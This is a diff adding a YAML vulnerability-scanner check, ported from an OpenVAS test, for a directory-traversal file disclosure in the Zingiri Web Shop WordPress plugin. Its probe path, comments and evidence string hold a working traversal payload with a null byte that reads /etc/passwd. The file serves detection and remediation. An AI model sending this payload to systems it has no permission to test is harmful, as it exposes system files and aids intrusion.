@@ -1,0 +1,102 @@
+# WordPress Zingiri Web Shop 2.2.0 fws/ajax/init.inc.php wpabspath file disclosure (no CVE)
+#
+# wp-content/plugins/zingiri-web-shop/fws/ajax/init.inc.php includes a file built from the wpabspath parameter, so
+# wpabspath=../../../../etc/passwd%00 (null byte ends the added suffix) shows /etc/passwd.
+#
+# Detection (QoD 75): the request of the NVT (15 "..%2f" segments, /etc/passwd, %00) must answer 200 with a passwd entry.
+# Control: the same request for a file that cannot exist must not, so catch-all servers are not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_wordpress_zingiri_web_shop_rfi_vuln.nasl (GPL-2.0-only). Improvement over
+# the NVT: nonexistent-file control. The NVT is titled remote file inclusion but only tests the traversal.
+uid: 036cfcec-92b3-4dc3-b5e2-d593b6074441
+name: "WordPress Zingiri Web Shop init.inc.php wpabspath local file disclosure"
+description: |
+  The Zingiri Web Shop plugin 2.2.0 for WordPress uses the wpabspath parameter of fws/ajax/init.inc.php as part of a
+  file path without sanitising it, which lets anyone read local files with a directory traversal.
+
+  This check requests that script under the web root, /wordpress and /wp with wpabspath set to a traversal to
+  /etc/passwd ended by a null byte, and reports the plugin when the reply holds a passwd entry. The same request for
+  a file that cannot exist must not return one, so catch-all servers are not reported.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [wordpress, zingiri, lfi, file-disclosure]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-r
+    action: set_var
+    var_name: r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: probe-dir
+    action: set_var
+    var_name: dir
+    var_value: ""
+    loop:
+      var: dir
+      over: ["", "/wordpress", "/wp"]
+
+  - id: probe
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/wp-content/plugins/zingiri-web-shop/fws/ajax/init.inc.php?wpabspath=..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc/passwd%00"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: r
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(r.body) == "string" { r.body } else { "" };
+      #{ ok: r.status == 200 && ereg("root:.*:0:[01]:", b) }
+    store_as: m
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    condition: "m.ok"
+    path: "{{dir}}/wp-content/plugins/zingiri-web-shop/fws/ajax/init.inc.php?wpabspath=..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc/{{g.ctl}}%00"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: m.ok && ctl.status > 0 && !ereg("root:.*:0:[01]:", b) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "WordPress Zingiri Web Shop init.inc.php wpabspath local file disclosure"
+        description: "The wpabspath parameter of init.inc.php with a traversal to /etc/passwd returned a passwd entry, while the same request for a file that does not exist did not."
+        remediation: "Update or remove the Zingiri Web Shop plugin, or block direct access to its fws/ajax scripts for untrusted clients."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/wp-content/plugins/zingiri-web-shop/fws/ajax/init.inc.php?wpabspath=..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc/passwd%00 included the file"
+      stop: true
